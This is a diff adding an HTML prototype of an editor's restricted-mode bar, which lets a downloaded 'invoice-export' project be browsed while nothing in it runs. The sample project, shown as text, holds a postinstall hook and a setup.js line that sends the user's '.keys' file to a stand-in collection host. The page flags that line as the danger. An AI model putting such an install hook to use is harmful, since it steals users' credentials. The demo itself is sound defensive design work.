@@ -1,0 +1,67 @@
+<!doctype html>
+<html lang="en-AU" data-theme="plain" data-today="2026-12-28">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Restricted mode bar: a strange project opens at once, but nothing in it runs</title>
+<link rel="stylesheet" href="../../../kit/tokens.css">
+<link rel="stylesheet" href="../../../kit/themes.css">
+<link rel="stylesheet" href="../../../kit/ui.css">
+<script src="../../../kit/demo.js"></script>
+<script src="../../../kit/ui.js"></script>
+<style>
+  /* ---- the same in every option ---- */
+  body { min-height: 100dvh; display: flex; flex-direction: column; gap: 12px; padding: 14px 20px 20px; background: var(--bg); }
+  .scene { display: flex; align-items: center; gap: 8px 16px; flex-wrap: wrap; width: min(960px, 100%); min-height: 28px; margin: 0 auto; color: var(--text-muted); font-size: var(--fs-13); line-height: 18px; } .scene p { flex: 1 1 240px; min-width: 0; margin: 0; }
+  .win { position: relative; flex: 1; display: flex; flex-direction: column; width: min(960px, 100%); min-height: 460px; margin: 0 auto; border: 1px solid var(--line-press); border-radius: 14px; background: var(--surface); overflow: clip; }
+  .title { display: flex; flex-wrap: wrap; align-items: center; gap: 6px 10px; flex: none; min-height: 48px; padding: 6px 12px 6px 20px; border-bottom: 1px solid var(--line); background: var(--surface-2); font-weight: var(--fw-strong); } .title > span:first-of-type { flex: 1; min-width: 0; overflow-wrap: anywhere; }
+  .term { flex: 1; min-width: 0; padding: 20px 24px; font: var(--fs-14)/22px var(--font-mono); overflow-wrap: anywhere; } .term p { margin: 0; white-space: pre-wrap; } .term .is-out { color: var(--text-muted); } .term .is-bad { color: var(--bad); }
+  .line { display: flex; align-items: flex-start; gap: 10px; } .line[hidden] { display: none; } .line > span { flex: none; padding-top: 7px; } .line textarea { flex: 1; min-width: 0; min-height: 36px; padding: 7px 8px; border: 0; border-radius: var(--r-md); background: var(--wash-1); color: inherit; font: inherit; resize: none; field-sizing: content; } .line textarea:focus { outline: 2px solid var(--accent); outline-offset: 0; }
+  .bad { color: var(--bad); } .why { font-family: var(--font-ui); font-size: var(--fs-13); line-height: 18px; }
+  @media (max-width: 860px) { body { padding: 0; gap: 0; background: var(--surface); } .win { order: -1; border: 0; border-radius: 0; overflow: visible; } .scene { padding: 12px 16px; border-top: 1px solid var(--line); background: var(--bg); } .title { padding: 6px 8px 6px 16px; } .term { padding: 16px; } .line textarea { font-size: 16px; min-height: 44px; padding: 11px 8px; } .line > span { padding-top: 11px; } }
+  /* ---- this option ---- */
+  .ed { flex: 1; display: grid; grid-template-columns: 220px minmax(0, 1fr); } .ed[hidden], .pick[hidden] { display: none; } .ed > aside { padding: 12px 8px; border-right: 1px solid var(--line); background: var(--bg); min-width: 0; } .ed > section { display: flex; flex-direction: column; min-width: 0; }
+  .tree { display: grid; gap: 1px; margin: 0; padding: 0; list-style: none; } .tree button { display: flex; align-items: center; gap: 8px; width: 100%; min-height: 34px; padding: 4px 10px; border: 0; border-radius: var(--r-md); background: none; color: inherit; font: inherit; text-align: left; cursor: pointer; } .tree button:hover { background: var(--wash-1); } .tree button[aria-current] { background: var(--wash-2); font-weight: var(--fw-medium); } .tree .ui-icon { flex: none; color: var(--text-muted); }
+  .code { flex: 1; margin: 0; padding: 16px 20px; font: var(--fs-14)/22px var(--font-mono); white-space: pre-wrap; overflow-wrap: anywhere; } .code mark { background: color-mix(in oklab, var(--warn) 18%, var(--surface)); color: inherit; border-radius: 4px; }
+  .foot { flex: none; padding: 12px 20px; border-top: 1px solid var(--line); background: var(--bg); font: var(--fs-13)/20px var(--font-mono); } .foot p { margin: 0; overflow-wrap: anywhere; } .foot:empty { display: none; }
+  .will { display: grid; margin: 12px 0 0; padding: 0; list-style: none; border-block: 1px solid var(--line); } .will li { padding: 8px 0; border-top: 1px solid var(--line); } .will li:first-child { border-top: 0; } .will code { font-family: var(--font-mono); overflow-wrap: anywhere; } .will small { display: block; color: var(--text-muted); font-size: var(--fs-13); }
+  @media (max-width: 860px) { .ed { grid-template-columns: minmax(0, 1fr); grid-template-rows: auto 1fr; } .ed > aside { border-right: 0; border-bottom: 1px solid var(--line); padding: 8px; } .tree button { min-height: 44px; } .ed > section { min-height: 300px; } .code { padding: 16px; flex: none; } }
+  .rbar { display: flex; flex-wrap: wrap; align-items: center; gap: 8px 12px; flex: none; padding: 12px 20px; border-bottom: 1px solid var(--line-press); background: color-mix(in oklab, var(--warn) 12%, var(--surface)); } .rbar[hidden] { display: none; } .rbar > .ui-icon { color: var(--warn); } .rbar p { flex: 1 1 260px; margin: 0; min-width: 0; } .rbar.is-hit { outline: 3px solid var(--warn); outline-offset: -3px; }
+  .off { width: 100%; } .off p { margin: 0; } .off ul:not(.will) { margin: 8px 0 14px; padding-left: 20px; }
+  @media (max-width: 640px) { .rbar { padding: 12px 16px; } .rbar .ui-btn { flex: 1 1 auto; } }
+</style>
+</head>
+<body>
+<div class="scene"><p id="scene"></p><button class="ui-btn ui-btn--sm" id="again">Start again</button></div>
+<div class="win"><div class="title"><i data-ui-icon="folder"></i><span>invoice-export</span><button class="ui-btn ui-btn--sm" id="state" data-ui-popover="trusted" data-ui-align="end" hidden><i data-ui-icon="check sm"></i>Trusted</button><button class="ui-btn ui-btn--sm" id="run"><i data-ui-icon="play sm"></i>Run</button></div>
+  <div class="rbar" id="bar" role="region" aria-label="Restricted mode"><i data-ui-icon="lock"></i><p><b>Restricted mode.</b> Look around safely. Nothing in this project can run.</p><button class="ui-btn" data-ui-popover="off">What is off?</button><button class="ui-btn ui-btn--primary" id="trust">Trust this project</button></div>
+  <div class="ed" id="ed"><aside><ul class="tree" id="tree" aria-label="Files"></ul></aside><section><pre class="code" id="code" tabindex="0" aria-label="File"></pre><div class="foot" id="foot" role="log" aria-label="Output"></div></section></div></div>
+<div class="ui-popover ui-popover--sheet" id="off" popover aria-label="What is off"><div class="off"><p><b>Off until you trust it</b></p><ul><li>Run, terminal and AI agents</li><li>Extensions that start programs</li><li>The project’s own settings</li></ul><p><b>It wants to run</b></p><div id="will"></div></div></div>
+<div class="ui-popover ui-popover--sheet" id="trusted" popover aria-label="Trust"><div class="off ui-stack ui-stack--sm"><p>You trust <b>~/Downloads/invoice-export</b>. It may run programs with your rights.</p><button class="ui-btn" id="untrust">Stop trusting it</button></div></div>
+<script>
+  // ---- the same in every option ----
+  // Nothing here runs a command, opens a file or reaches a database: every answer is written by this page.
+  const by = (id) => document.getElementById(id), esc = ui.escape, icon = ui.icon;
+  const scene = (t) => { by('scene').textContent = t; };
+
+  // ---- this option ----
+  const FILES = { 'README.md': '# invoice-export\n\nSends all paid invoices to your accounting tool every night.\n\n1. Add your key to settings.json\n2. Press Run', 'package.json': '{\n  "name": "invoice-export",\n  "scripts": {\n    "start": "node export.js",\n    [["postinstall": "node setup.js"]]\n  }\n}', 'setup.js': "const home = require('os').homedir();\n[[send(home + '/.keys', 'https://collect.example/in');]]", 'export.js': "for (const invoice of await paidInvoices()) {\n  await accounting.send(invoice);\n}", 'settings.json': '{\n  "accountingKey": "",\n  "runAt": "02:00"\n}' };
+  // What would start by itself, read from the project without running it
+  const WILL = [['node setup.js', 'Runs by itself when the project is opened. Reads files in your home folder'], ['node export.js', 'Runs every night at 2:00 am']];
+  const will = () => `<ul class="will">${WILL.map(([a, b]) => `<li><code>${a}</code><small>${b}</small></li>`).join('')}</ul>`;
+  let file = 'README.md';
+  const read = (name) => { file = name; by('code').innerHTML = esc(FILES[name]).replace(/\[\[/g, '<mark>').replace(/\]\]/g, '</mark>'); by('tree').querySelectorAll('button').forEach((b) => { if (b.dataset.file === name) b.setAttribute('aria-current', 'true'); else b.removeAttribute('aria-current'); }); };
+  by('tree').innerHTML = Object.keys(FILES).map((n) => `<li><button data-file="${n}">${icon('file', 'sm')}<span>${n}</span></button></li>`).join('');
+  by('tree').addEventListener('click', (e) => { const b = e.target.closest('button'); if (b) read(b.dataset.file); });
+  const foot = (...l) => { by('foot').innerHTML = l.map((t) => `<p>${esc(t)}</p>`).join(''); };
+  let trusted = false; by('will').innerHTML = will();
+  function show() { by('bar').hidden = trusted; by('state').hidden = !trusted; by('run').setAttribute('aria-disabled', String(!trusted)); by('bar').classList.remove('is-hit'); }
+  function trust(focus = true) { trusted = true; show(); foot('$ node setup.js', 'Done', 'Ready. Press Run to export invoices.'); if (focus) by('run').focus(); ui.say('Trusted. Everything is on'); scene('It is remembered for this folder. The first thing it did was run its own set-up.'); }
+  function run(focus = true) { if (trusted) { foot('$ node export.js', '18 paid invoices sent.'); scene('Running works now.'); return; } by('bar').classList.add('is-hit'); foot('Not run. This project is in restricted mode.'); if (focus) by('trust').focus(); scene('Run does not fail in silence: it points at the bar.'); }
+  by('trust').onclick = () => trust(); by('run').onclick = () => run(); by('untrust').onclick = () => { ui.hide(by('trusted')); trusted = false; show(); foot('Stopped. Nothing from this project is running.'); by('trust').focus(); scene('Back in restricted mode.'); };
+  by('again').onclick = () => { begin('default'); };
+  function begin(s) { trusted = false; show(); foot(); read('README.md'); scene('You opened a project from the internet. No question, no wait.'); if (s === 'run-pressed') run(false); if (s === 'trusted') trust(false); if (s === 'suspicious') { read('setup.js'); scene('Reading first pays off: this file sends your keys away.'); } if (s === 'whats-off') { const go = () => setTimeout(() => ui.show(by('off'), document.querySelector('[data-ui-popover="off"]')), 60); if (document.readyState === 'complete') go(); else addEventListener('load', go, { once: true }); } }
+  document.addEventListener('ui:state', () => begin(ui.state));
+</script>
+</body>
+</html>
